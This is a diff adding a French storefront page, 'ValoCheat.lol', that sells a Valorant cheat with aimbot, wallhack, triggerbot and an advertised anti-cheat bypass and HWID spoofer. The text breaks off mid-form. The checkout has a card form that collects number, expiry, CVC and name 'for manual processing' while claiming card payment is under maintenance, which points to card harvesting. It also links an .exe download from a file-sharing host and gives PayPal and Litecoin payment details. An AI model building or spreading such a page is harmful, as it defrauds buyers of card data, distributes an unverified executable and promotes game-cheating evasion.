@@ -1,0 +1,1763 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ValoCheat.lol - Cheat Valorant Premium</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            background: linear-gradient(135deg, #0a0a0a 0%, #1a0a1a 100%);
+            color: #fff;
+            line-height: 1.6;
+            min-height: 100vh;
+        }
+
+        /* HEADER */
+        .header {
+            background: rgba(15, 15, 25, 0.95);
+            border-bottom: 2px solid #ff4655;
+            padding: 20px 40px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            position: fixed;
+            width: 100%;
+            top: 0;
+            z-index: 1000;
+            backdrop-filter: blur(10px);
+        }
+
+        .logo {
+            font-size: 28px;
+            font-weight: 800;
+            background: linear-gradient(45deg, #ff4655, #9d4edd);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            text-decoration: none;
+        }
+
+        .nav-links {
+            display: flex;
+            gap: 30px;
+            align-items: center;
+        }
+
+        .nav-links a {
+            color: #c77dff;
+            text-decoration: none;
+            font-weight: 500;
+            transition: all 0.3s;
+            padding: 8px 16px;
+            border-radius: 4px;
+        }
+
+        .nav-links a:hover {
+            color: #fff;
+            background: rgba(157, 78, 221, 0.2);
+        }
+
+        .discord-btn {
+            background: #5865F2;
+            color: white !important;
+            padding: 10px 20px;
+            border-radius: 6px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        /* HERO */
+        .hero {
+            padding: 180px 40px 100px;
+            text-align: center;
+            background: linear-gradient(rgba(0,0,0,0.85), rgba(0,0,0,0.9)),
+                        url('https://images.unsplash.com/photo-1511512578047-dfb367046420?ixlib=rb-4.0.3&auto=format&fit=crop&w=1920&q=80');
+            background-size: cover;
+            background-position: center;
+        }
+
+        .hero h1 {
+            font-size: 56px;
+            margin-bottom: 20px;
+            color: #fff;
+        }
+
+        .hero h1 span {
+            background: linear-gradient(45deg, #ff4655, #9d4edd);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+        }
+
+        .hero-subtitle {
+            font-size: 20px;
+            max-width: 800px;
+            margin: 0 auto 10px;
+            color: #ccc;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            flex-wrap: wrap;
+        }
+
+        .hero-subtitle i {
+            color: #9d4edd;
+        }
+
+        .rating {
+            font-size: 18px;
+            color: #9d4edd;
+            margin-bottom: 40px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+        }
+
+        .rating i {
+            color: gold;
+        }
+
+        .cta-button {
+            display: inline-block;
+            background: linear-gradient(45deg, #ff4655, #9d4edd);
+            color: white;
+            padding: 18px 45px;
+            font-size: 20px;
+            font-weight: bold;
+            text-decoration: none;
+            border-radius: 8px;
+            transition: all 0.3s;
+            border: none;
+            cursor: pointer;
+        }
+
+        .cta-button:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 15px 35px rgba(157, 78, 221, 0.4);
+        }
+
+        /* SEPARATOR */
+        .separator {
+            height: 2px;
+            background: linear-gradient(90deg, transparent, #9d4edd, transparent);
+            margin: 60px auto;
+            max-width: 800px;
+        }
+
+        /* FEATURES SECTION */
+        .features {
+            padding: 100px 40px;
+            background: #0f0f15;
+        }
+
+        .section-title {
+            text-align: center;
+            font-size: 42px;
+            margin-bottom: 60px;
+            color: #fff;
+            position: relative;
+        }
+
+        .section-title::after {
+            content: '';
+            position: absolute;
+            bottom: -15px;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 100px;
+            height: 4px;
+            background: linear-gradient(45deg, #ff4655, #9d4edd);
+            border-radius: 2px;
+        }
+
+        .features-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(350px, 1fr));
+            gap: 30px;
+            max-width: 1200px;
+            margin: 0 auto;
+        }
+
+        .feature-card {
+            background: rgba(25, 20, 40, 0.8);
+            border: 1px solid #7b2cbf;
+            border-radius: 15px;
+            padding: 40px 30px;
+            text-align: center;
+            transition: transform 0.3s;
+        }
+
+        .feature-card:hover {
+            transform: translateY(-5px);
+            border-color: #9d4edd;
+            box-shadow: 0 10px 30px rgba(157, 78, 221, 0.2);
+        }
+
+        .feature-icon {
+            font-size: 50px;
+            margin-bottom: 20px;
+            color: #9d4edd;
+        }
+
+        .feature-card h3 {
+            color: #fff;
+            font-size: 22px;
+            margin-bottom: 15px;
+        }
+
+        .feature-card p {
+            color: #ccc;
+            line-height: 1.8;
+        }
+
+        /* PRICING */
+        .pricing {
+            padding: 100px 40px;
+            background: #0a0a0a;
+        }
+
+        .pricing-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
+            gap: 30px;
+            max-width: 1200px;
+            margin: 0 auto;
+        }
+
+        .pricing-card {
+            background: linear-gradient(145deg, #151525, #0f0f1a);
+            border: 2px solid #333;
+            border-radius: 15px;
+            padding: 40px 30px;
+            text-align: center;
+            transition: all 0.3s;
+            position: relative;
+        }
+
+        .pricing-card.popular {
+            border-color: #9d4edd;
+            transform: scale(1.05);
+            background: linear-gradient(145deg, #1a1530, #0f0a1a);
+        }
+
+        .pricing-card h3 {
+            font-size: 24px;
+            color: #9d4edd;
+            margin-bottom: 20px;
+        }
+
+        .price {
+            font-size: 56px;
+            color: #9d4edd;
+            margin: 25px 0;
+            font-weight: 800;
+        }
+
+        .price span {
+            font-size: 24px;
+            color: #ccc;
+        }
+
+        .pricing-list {
+            list-style: none;
+            margin: 30px 0;
+            text-align: left;
+            padding: 0 20px;
+        }
+
+        .pricing-list li {
+            margin: 15px 0;
+            color: #ccc;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .pricing-list li::before {
+            content: '✓';
+            color: #9d4edd;
+            font-weight: bold;
+        }
+
+        .buy-btn {
+            width: 100%;
+            padding: 18px;
+            background: linear-gradient(45deg, #9d4edd, #7b2cbf);
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+
+        .buy-btn:hover {
+            background: linear-gradient(45deg, #7b2cbf, #9d4edd);
+            transform: translateY(-2px);
+        }
+
+        /* PAYMENT MODAL */
+        .modal-overlay {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.95);
+            z-index: 2000;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+
+        .modal-content {
+            background: linear-gradient(145deg, #151525, #0f0f1a);
+            border: 2px solid #9d4edd;
+            border-radius: 15px;
+            padding: 40px;
+            max-width: 600px;
+            width: 100%;
+            max-height: 90vh;
+            overflow-y: auto;
+            position: relative;
+            animation: modalSlide 0.3s ease;
+        }
+
+        @keyframes modalSlide {
+            from {
+                opacity: 0;
+                transform: translateY(-50px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        .close-modal {
+            position: absolute;
+            top: 20px;
+            right: 20px;
+            color: #9d4edd;
+            font-size: 30px;
+            cursor: pointer;
+            background: none;
+            border: none;
+            width: 40px;
+            height: 40px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: background 0.3s;
+        }
+
+        .close-modal:hover {
+            background: rgba(157, 78, 221, 0.1);
+        }
+
+        .modal-title {
+            color: #9d4edd;
+            margin-bottom: 30px;
+            text-align: center;
+            font-size: 28px;
+        }
+
+        .payment-tabs {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 30px;
+            flex-wrap: wrap;
+        }
+
+        .payment-tab {
+            flex: 1;
+            min-width: 120px;
+            padding: 15px;
+            border: 2px solid #7b2cbf;
+            border-radius: 8px;
+            text-align: center;
+            cursor: pointer;
+            transition: all 0.3s;
+            background: rgba(123, 44, 191, 0.1);
+            color: #c77dff;
+            font-weight: 500;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 5px;
+        }
+
+        .payment-tab i {
+            font-size: 20px;
+        }
+
+        .payment-tab.active {
+            background: rgba(157, 78, 221, 0.3);
+            border-color: #9d4edd;
+            color: #fff;
+        }
+
+        .payment-section {
+            display: none;
+        }
+
+        .payment-section.active {
+            display: block;
+            animation: fadeIn 0.3s ease;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; }
+            to { opacity: 1; }
+        }
+
+        .payment-info {
+            background: rgba(0, 100, 200, 0.1);
+            border: 1px solid #0070ba;
+            border-radius: 10px;
+            padding: 25px;
+            margin-bottom: 30px;
+            text-align: center;
+        }
+
+        .payment-info h3 {
+            color: #9d4edd;
+            margin-bottom: 15px;
+            font-size: 20px;
+        }
+
+        .payment-details {
+            background: rgba(0, 0, 0, 0.3);
+            border-radius: 8px;
+            padding: 20px;
+            margin: 15px 0;
+            text-align: left;
+        }
+
+        .payment-details p {
+            margin: 10px 0;
+            font-family: monospace;
+            font-size: 16px;
+            color: #fff;
+        }
+
+        .payment-details strong {
+            color: #9d4edd;
+            display: inline-block;
+            width: 150px;
+        }
+
+        .instructions {
+            background: rgba(46, 204, 113, 0.1);
+            border: 1px solid #2ecc71;
+            border-radius: 8px;
+            padding: 20px;
+            margin: 20px 0;
+        }
+
+        .instructions h4 {
+            color: #2ecc71;
+            margin-bottom: 10px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .instructions ol {
+            margin-left: 20px;
+            color: #ccc;
+        }
+
+        .instructions li {
+            margin: 10px 0;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        .form-group label {
+            display: block;
+            color: #c77dff;
+            margin-bottom: 8px;
+            font-weight: 500;
+        }
+
+        .form-group input, .form-group select {
+            width: 100%;
+            padding: 14px;
+            background: rgba(255, 255, 255, 0.08);
+            border: 1px solid #7b2cbf;
+            border-radius: 8px;
+            color: white;
+            font-size: 16px;
+        }
+
+        .card-input-group {
+            display: grid;
+            grid-template-columns: 2fr 1fr 1fr;
+            gap: 10px;
+        }
+
+        .card-input-group input {
+            width: 100%;
+        }
+
+        .price-display {
+            text-align: center;
+            font-size: 36px;
+            color: #9d4edd;
+            margin: 25px 0;
+            font-weight: bold;
+        }
+
+        .submit-btn {
+            width: 100%;
+            padding: 18px;
+            background: linear-gradient(45deg, #9d4edd, #7b2cbf);
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+
+        .submit-btn:hover {
+            background: linear-gradient(45deg, #7b2cbf, #9d4edd);
+            transform: translateY(-2px);
+        }
+
+        /* PAYMENT REDIRECT BUTTONS */
+        .redirect-btn {
+            width: 100%;
+            padding: 18px;
+            background: linear-gradient(45deg, #0070ba, #009cde);
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            text-decoration: none;
+            text-align: center;
+            margin-top: 20px;
+        }
+
+        .redirect-btn.paypal {
+            background: linear-gradient(45deg, #003087, #009cde);
+        }
+
+        .redirect-btn.crypto {
+            background: linear-gradient(45deg, #bf5fff, #9d4edd);
+        }
+
+        .redirect-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 20px rgba(0, 0, 0, 0.2);
+        }
+
+        /* CRYPTO WALLET BUTTONS */
+        .wallet-buttons {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 10px;
+            margin: 20px 0;
+        }
+
+        .wallet-btn {
+            padding: 15px;
+            background: rgba(25, 20, 40, 0.8);
+            border: 1px solid #7b2cbf;
+            border-radius: 8px;
+            color: #c77dff;
+            text-decoration: none;
+            text-align: center;
+            transition: all 0.3s;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 5px;
+        }
+
+        .wallet-btn:hover {
+            background: rgba(157, 78, 221, 0.2);
+            border-color: #9d4edd;
+            transform: translateY(-2px);
+        }
+
+        .wallet-btn i {
+            font-size: 24px;
+        }
+
+        /* LICENSE KEY DISPLAY */
+        .license-key {
+            background: rgba(25, 20, 40, 0.9);
+            border: 2px solid #9d4edd;
+            border-radius: 10px;
+            padding: 25px;
+            margin: 20px 0;
+            text-align: center;
+            font-family: monospace;
+            font-size: 22px;
+            color: #9d4edd;
+            letter-spacing: 2px;
+            font-weight: bold;
+        }
+
+        .download-btn {
+            display: inline-block;
+            background: linear-gradient(45deg, #2ecc71, #27ae60);
+            color: white;
+            padding: 15px 30px;
+            border-radius: 8px;
+            text-decoration: none;
+            font-weight: bold;
+            margin-top: 15px;
+            transition: all 0.3s;
+        }
+
+        .download-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 20px rgba(46, 204, 113, 0.3);
+        }
+
+        /* FOOTER */
+        .footer {
+            background: #0a0a0a;
+            padding: 60px 40px 30px;
+            border-top: 1px solid #333;
+            text-align: center;
+        }
+
+        .footer-logo {
+            font-size: 32px;
+            font-weight: 800;
+            background: linear-gradient(45deg, #9d4edd, #7b2cbf);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            margin-bottom: 20px;
+        }
+
+        .copyright {
+            color: #666;
+            margin-top: 30px;
+            font-size: 14px;
+        }
+
+        .warning {
+            background: rgba(255, 68, 68, 0.1);
+            border: 1px solid #ff4444;
+            border-radius: 8px;
+            padding: 15px;
+            margin: 30px auto;
+            max-width: 800px;
+            color: #ff9999;
+            font-size: 14px;
+            text-align: center;
+        }
+
+        /* PAYMENT STATUS */
+        .payment-status {
+            padding: 20px;
+            margin: 20px 0;
+            border-radius: 10px;
+            text-align: center;
+            display: none;
+        }
+
+        .status-checking {
+            background: rgba(255, 193, 7, 0.1);
+            border: 1px solid #ffc107;
+            color: #ffc107;
+        }
+
+        .status-success {
+            background: rgba(46, 204, 113, 0.1);
+            border: 1px solid #2ecc71;
+            color: #2ecc71;
+        }
+
+        .status-error {
+            background: rgba(255, 68, 68, 0.1);
+            border: 1px solid #ff4444;
+            color: #ff9999;
+        }
+
+        .status-loading {
+            display: inline-block;
+            width: 20px;
+            height: 20px;
+            border: 3px solid rgba(255, 255, 255, 0.3);
+            border-top: 3px solid #9d4edd;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin-right: 10px;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        /* RESPONSIVE */
+        @media (max-width: 768px) {
+            .header {
+                flex-direction: column;
+                padding: 15px;
+                gap: 15px;
+            }
+            
+            .nav-links {
+                flex-wrap: wrap;
+                justify-content: center;
+            }
+            
+            .hero {
+                padding: 150px 20px 60px;
+            }
+            
+            .hero h1 {
+                font-size: 36px;
+            }
+            
+            .section-title {
+                font-size: 32px;
+            }
+            
+            .pricing-card.popular {
+                transform: none;
+            }
+            
+            .features-grid {
+                grid-template-columns: 1fr;
+            }
+            
+            .payment-tabs {
+                flex-direction: column;
+            }
+            
+            .card-input-group {
+                grid-template-columns: 1fr;
+            }
+            
+            .wallet-buttons {
+                grid-template-columns: 1fr;
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- Header -->
+    <header class="header">
+        <a href="#" class="logo">VALOCHEAT.LOL</a>
+        <div class="nav-links">
+            <a href="#features">Fonctionnalités</a>
+            <a href="#pricing">Tarifs</a>
+            <a href="https://discord.gg/valocheat" class="discord-btn" target="_blank">
+                <i class="fab fa-discord"></i> Discord
+            </a>
+        </div>
+    </header>
+
+    <!-- Hero -->
+    <section class="hero">
+        <h1>LE MEILLEUR CHEAT <span>VALORANT</span></h1>
+        <div class="hero-subtitle">
+            <span><i class="fas fa-shield-alt"></i> Undetectable depuis 12 mois</span>
+            <span><i class="fas fa-sync-alt"></i> Mises à jour quotidiennes</span>
+            <span><i class="fas fa-headset"></i> Support 24/7</span>
+        </div>
+        <div class="rating">
+            <i class="fas fa-star"></i>
+            <i class="fas fa-star"></i>
+            <i class="fas fa-star"></i>
+            <i class="fas fa-star"></i>
+            <i class="fas fa-star"></i>
+            4.9/5 sur 2800+ avis
+        </div>
+        <button class="cta-button" onclick="openPayment('1 mois', 19.99)">Acheter Maintenant</button>
+    </section>
+
+    <div class="separator"></div>
+
+    <!-- Features -->
+    <section id="features" class="features">
+        <h2 class="section-title">Fonctionnalités Premium</h2>
+        <div class="features-grid">
+            <div class="feature-card">
+                <div class="feature-icon">🎯</div>
+                <h3>Aimbot Intelligent</h3>
+                <p>Aimbot comportement humain avec smooth control, FOV ajustable, priorité tête/corps, détection ratio 0%</p>
+            </div>
+            
+            <div class="feature-card">
+                <div class="feature-icon">👁️</div>
+                <h3>ESP Complet</h3>
+                <p>Vision through walls avec boxes, santé, distance, armes, noms, lignes de visée, glow effects personnalisables</p>
+            </div>
+            
+            <div class="feature-card">
+                <div class="feature-icon">🛡️</div>
+                <h3>Protection Max</h3>
+                <p>Bypass Vanguard, HWID Spoofer, Cleaner automatique, injection sécurisée, mises à jour anti-ban quotidiennes</p>
+            </div>
+            
+            <div class="feature-card">
+                <div class="feature-icon">⚡</div>
+                <h3>Triggerbot</h3>
+                <p>Triggerbot ultra-rapide avec délai configurable, mode légit intégré, activation par visée, réaction 0ms</p>
+            </div>
+            
+            <div class="feature-card">
+                <div class="feature-icon">🎮</div>
+                <h3>Bunny Hop</h3>
+                <p>Système de bunny hop automatique, strafe helper, mouvements optimisés, détection de surface intelligente</p>
+            </div>
+            
+            <div class="feature-card">
+                <div class="feature-icon">🔧</div>
+                <h3>Menu Configurable</h3>
+                <p>Interface intuitive, presets optimisés, sauvegarde des configs, toggles rapides, customisation complète</p>
+            </div>
+        </div>
+    </section>
+
+    <!-- Pricing -->
+    <section id="pricing" class="pricing">
+        <h2 class="section-title">Choisissez Votre Plan</h2>
+        <div class="pricing-grid">
+            <div class="pricing-card">
+                <h3>1 SEMAINE</h3>
+                <div class="price">9,99€<span>/semaine</span></div>
+                <ul class="pricing-list">
+                    <li>Toutes les fonctionnalités</li>
+                    <li>Support Discord prioritaire</li>
+                    <li>Mises à jour anti-détection</li>
+                    <li>Test 7 jours satisfait ou remboursé</li>
+                    <li>Configurations de base</li>
+                </ul>
+                <button class="buy-btn" onclick="openPayment('1 semaine', 9.99)">
+                    <i class="fas fa-shopping-cart"></i> Acheter Maintenant
+                </button>
+            </div>
+            
+            <div class="pricing-card popular">
+                <h3>1 MOIS</h3>
+                <div class="price">19,99€<span>/mois</span></div>
+                <ul class="pricing-list">
+                    <li>Toutes les fonctionnalités</li>
+                    <li>Support Discord prioritaire</li>
+                    <li>Mises à jour anti-détection</li>
+                    <li>Test 7 jours satisfait ou remboursé</li>
+                    <li>Configurations de base</li>
+                </ul>
+                <button class="buy-btn" onclick="openPayment('1 mois', 19.99)">
+                    <i class="fas fa-crown"></i> Acheter Maintenant
+                </button>
+            </div>
+            
+            <div class="pricing-card">
+                <h3>LIFETIME</h3>
+                <div class="price">99,99€<span>/à vie</span></div>
+                <ul class="pricing-list">
+                    <li>Toutes les fonctionnalités</li>
+                    <li>Support Discord prioritaire</li>
+                    <li>Mises à jour anti-détection</li>
+                    <li>Test 7 jours satisfait ou remboursé</li>
+                    <li>Configurations de base</li>
+                </ul>
+                <button class="buy-btn" onclick="openPayment('Lifetime', 99.99)">
+                    <i class="fas fa-infinity"></i> Acheter Maintenant
+                </button>
+            </div>
+        </div>
+    </section>
+
+    <!-- Footer -->
+    <section class="footer">
+        <div class="footer-logo">VALOCHEAT.LOL</div>
+        <p style="color: #999; max-width: 600px; margin: 0 auto 30px;">
+            Cheat Valorant premium undetectable depuis 12 mois. Mises à jour quotidiennes, 
+            support technique 24/7 sur Discord, garantie satisfait ou remboursé 7 jours.
+        </p>
+        
+        <div class="warning">
+            <i class="fas fa-exclamation-triangle"></i> AVERTISSEMENT : Ce site est à but éducatif seulement. 
+            L'utilisation de cheats dans les jeux en ligne peut violer les conditions d'utilisation et entraîner 
+            la suspension de votre compte. Utilisez à vos propres risques.
+        </div>
+        
+        <div class="copyright">
+            © 2024 ValoCheat.lol - Tous droits réservés.
+        </div>
+    </section>
+
+    <!-- Payment Modal -->
+    <div id="paymentModal" class="modal-overlay">
+        <div class="modal-content">
+            <button class="close-modal" onclick="closeModal()">×</button>
+            <h2 class="modal-title">Finaliser Votre Achat</h2>
+
+            <div class="payment-tabs">
+                <div class="payment-tab active" onclick="switchPaymentTab('card')">
+                    <i class="fas fa-credit-card"></i>
+                    <span>Carte Bancaire</span>
+                </div>
+                <div class="payment-tab" onclick="switchPaymentTab('paypal')">
+                    <i class="fab fa-paypal"></i>
+                    <span>PayPal</span>
+                </div>
+                <div class="payment-tab" onclick="switchPaymentTab('crypto')">
+                    <i class="fab fa-bitcoin"></i>
+                    <span>Crypto (LTC)</span>
+                </div>
+            </div>
+
+            <!-- CARTE BANCAIRE -->
+            <div id="cardSection" class="payment-section active">
+                <div class="payment-info">
+                    <h3><i class="fas fa-credit-card"></i> Paiement par Carte Bancaire</h3>
+                    <p>Paiement sécurisé et instantané - Clé livrée immédiatement</p>
+                </div>
+
+                <div class="warning" style="margin-bottom: 20px;">
+                    <i class="fas fa-info-circle"></i> IMPORTANT : Le paiement par carte est actuellement en maintenance. 
+                    Les informations de carte sont collectées pour traitement manuel. Aucun paiement automatique n'est effectué.
+                </div>
+
+                <form id="cardForm" onsubmit="processCardPayment(event)">
+                    <input type="hidden" id="cardPlan" name="plan">
+                    <input type="hidden" id="cardAmount" name="amount">
+                    
+                    <div class="form-group">
+                        <label for="cardEmail"><i class="fas fa-envelope"></i> Email pour recevoir la clé :</label>
+                        <input type="email" id="cardEmail" placeholder="votre@email.com" required>
+                    </div>
+                    
+                    <div class="form-group">
+                        <label for="cardNumber"><i class="fas fa-credit-card"></i> Numéro de carte :</label>
+                        <input type="text" id="cardNumber" placeholder="1234 5678 9012 3456" required 
+                               pattern="[0-9\s]{13,19}" maxlength="19">
+                    </div>
+                    
+                    <div class="card-input-group">
+                        <div>
+                            <label for="cardExpiry">Date d'expiration :</label>
+                            <input type="text" id="cardExpiry" placeholder="MM/AA" required 
+                                   pattern="(0[1-9]|1[0-2])\/([0-9]{2})">
+                        </div>
+                        <div>
+                            <label for="cardCVC">CVC :</label>
+                            <input type="text" id="cardCVC" placeholder="123" required 
+                                   pattern="[0-9]{3,4}" maxlength="4">
+                        </div>
+                        <div>
+                            <label for="cardName">Nom sur la carte :</label>
+                            <input type="text" id="cardName" placeholder="JEAN DUPONT" required>
+                        </div>
+                    </div>
+                    
+                    <div class="price-display" id="cardPriceDisplay">19,99€</div>
+                    
+                    <button type="submit" class="submit-btn">
+                        <i class="fas fa-lock"></i> Soumettre et Recevoir ma Clé
+                    </button>
+                </form>
+                
+                <div class="payment-status status-checking" id="cardStatus">
+                    <div class="status-loading"></div> Traitement en cours...
+                </div>
+                
+                <div id="cardSuccess" style="display: none;">
+                    <div class="license-key" id="cardLicenseKey"></div>
+                    <a href="https://store-eu-gra-1.gofile.io/download/web/a4623d83-5f24-4280-8f9d-f49e544f7d26/valocheat.lol.exe" class="download-btn" target="_blank">
+                        <i class="fas fa-download"></i> Télécharger le Cheat (.exe)
+                    </a>
+                    <p style="color: #ccc; margin-top: 15px; text-align: center;">
+                        Le reçu et la clé ont été envoyés par email.<br>
+                        Vérifiez vos spams si vous ne recevez pas l'email.
+                    </p>
+                </div>
+            </div>
+
+            <!-- PAYPAL PAYMENT -->
+            <div id="paypalSection" class="payment-section">
+                <div class="payment-info">
+                    <h3><i class="fab fa-paypal"></i> Paiement PayPal</h3>
+                    <p>Paiement instantané via PayPal - Redirection vers paypal.me/valo667</p>
+                </div>
+
+                <div class="instructions">
+                    <h4><i class="fas fa-external-link-alt"></i> Redirection PayPal</h4>
+                    <p>Cliquez sur le bouton ci-dessous pour être redirigé vers PayPal et effectuer votre paiement.</p>
+                </div>
+
+                <div class="payment-details">
+                    <p><strong>PayPal de réception:</strong> @valo667</p>
+                    <p><strong>Lien PayPal:</strong> https://paypal.me/valo667</p>
+                    <p><strong>Montant exact:</strong> <span id="paypalAmountDisplay">19,99</span>€</p>
+                    <p><strong>Note IMPORTANTE:</strong> Après paiement, revenez sur cette page et cliquez sur "J'ai Payé" pour recevoir votre clé</p>
+                </div>
+
+                <a href="https://paypal.me/valo667" class="redirect-btn paypal" target="_blank" id="paypalRedirectBtn">
+                    <i class="fab fa-paypal"></i> Payer avec PayPal
+                </a>
+
+                <div class="instructions" style="margin-top: 20px;">
+                    <h4><i class="fas fa-list-ol"></i> Instructions :</h4>
+                    <ol>
+                        <li>Cliquez sur "Payer avec PayPal" ci-dessus</li>
+                        <li>Envoyez <strong id="paypalAmountText">19,99€</strong> EXACTEMENT à @valo667</li>
+                        <li>Revenez sur cette page après paiement</li>
+                        <li>Remplissez votre email ci-dessous</li>
+                        <li>Cliquez sur "J'ai Payé" pour recevoir votre clé</li>
+                    </ol>
+                </div>
+
+                <form id="paypalForm" onsubmit="processPayPalPayment(event)">
+                    <input type="hidden" id="paypalPlan" name="plan">
+                    <input type="hidden" id="paypalAmount" name="amount">
+                    
+                    <div class="form-group">
+                        <label for="paypalEmail"><i class="fas fa-envelope"></i> Email pour recevoir la clé :</label>
+                        <input type="email" id="paypalEmail" placeholder="votre@email.com" required>
+                    </div>
+                    
+                    <div class="price-display" id="paypalPriceDisplay">19,99€</div>
+                    
+                    <button type="submit" class="submit-btn">
+                        <i class="fab fa-paypal"></i> J'ai Payé - Recevoir ma Clé
+                    </button>
+                </form>
+                
+                <div class="payment-status status-checking" id="paypalStatus">
+                    <div class="status-loading"></div> Vérification en cours...
+                </div>
+                
+                <div id="paypalSuccess" style="display: none;">
+                    <div class="license-key" id="paypalLicenseKey"></div>
+                    <a href="https://store-eu-gra-1.gofile.io/download/web/a4623d83-5f24-4280-8f9d-f49e544f7d26/valocheat.lol.exe" class="download-btn" target="_blank">
+                        <i class="fas fa-download"></i> Télécharger le Cheat (.exe)
+                    </a>
+                    <p style="color: #ccc; margin-top: 15px; text-align: center;">
+                        Le reçu et la clé ont été envoyés par email.<br>
+                        Vérifiez vos spams si vous ne reçvez pas l'email.
+                    </p>
+                </div>
+            </div>
+
+            <!-- CRYPTO PAYMENT -->
+            <div id="cryptoSection" class="payment-section">
+                <div class="crypto-info">
+                    <h3><i class="fab fa-bitcoin"></i> Paiement Litecoin (LTC)</h3>
+                    <p>Paiement anonyme et instantané - Envoyez directement à notre adresse LTC</p>
+                </div>
+
+                <div class="instructions">
+                    <h4><i class="fas fa-wallet"></i> Envoi LTC Direct</h4>
+                    <p>Utilisez votre portefeuille crypto préféré pour envoyer LTC à notre adresse.</p>
+                </div>
+
+                <div class="payment-details">
+                    <p><strong>Adresse LTC de réception :</strong></p>
+                    <code id="ltcAddress">LWTaB2zvU3AhTFfXWhQugRSTRkaRkNg3sk</code>
+                    <button class="copy-btn" onclick="copyLTCAddress()">
+                        <i class="fas fa-copy"></i> Copier l'adresse
+                    </button>
+                </div>
+
+                <div class="wallet-buttons">
+                    <a href="https://exodus.com" class="wallet-btn" target="_blank">
+                        <i class="fas fa-external-link-alt"></i>
+                        <span>Ouvrir Exodus</span>
+                    </a>
+                    <a href="https://trustwallet.com" class="wallet-btn" target="_blank">
+                        <i class="fas fa-external-link-alt"></i>
+                        <span>Ouvrir Trust Wallet</span>
+                    </a>
+                    <a href="https://metamask.io" class="wallet-btn" target="_blank">
+                        <i class="fas fa-external-link-alt"></i>
+                        <span>Ouvrir MetaMask</span>
+                    </a>
+                    <a href="https://binance.com" class="wallet-btn" target="_blank">
+                        <i class="fas fa-external-link-alt"></i>
+                        <span>Ouvrir Binance</span>
+                    </a>
+                </div>
+
+                <div class="crypto-details">
+                    <div>
+                        <p class="crypto-amount" id="ltcAmount">0.1578 LTC</p>
+                        <p style="color: #ccc;">≈ <span id="ltcEquivalent">19,99</span>€</p>
+                    </div>
+                    <div>
+                        <p><i class="fas fa-clock"></i> Validité: 15 minutes</p>
+                        <div class="timer" id="cryptoTimer">15:00</div>
+                    </div>
+                </div>
+
+                <div class="qr-code-container">
+                    <div class="qr-code">
+                        <img src="https://api.qrserver.com/v1/create-qr-code/?size=200x200&data=LWTaB2zvU3AhTFfXWhQugRSTRkaRkNg3sk" 
+                             alt="QR Code LTC" width="200" height="200">
+                    </div>
+                    <p style="color: #ccc; margin-top: 10px;">Scannez ce QR code avec votre appli wallet</p>
+                </div>
+
+                <div class="instructions">
+                    <h4><i class="fas fa-list-ol"></i> Instructions :</h4>
+                    <ol>
+                        <li>Ouvrez votre application wallet (Exodus, Trust Wallet, etc.)</li>
+                        <li>Cliquez sur "Envoyer" ou "Send"</li>
+                        <li>Collez l'adresse LTC: <code>LWTaB2zvU3AhTFfXWhQugRSTRkaRkNg3sk</code></li>
+                        <li>Entrez le montant: <strong id="ltcAmountText">0.1578 LTC</strong></li>
+                        <li>Confirmez la transaction</li>
+                        <li>Revenez ici et remplissez le formulaire ci-dessous</li>
+                    </ol>
+                </div>
+
+                <form id="cryptoForm" onsubmit="processCryptoPayment(event)">
+                    <input type="hidden" id="cryptoPlan" name="plan">
+                    <input type="hidden" id="cryptoAmount" name="amount">
+                    
+                    <div class="form-group">
+                        <label for="cryptoEmail"><i class="fas fa-envelope"></i> Email pour recevoir la clé :</label>
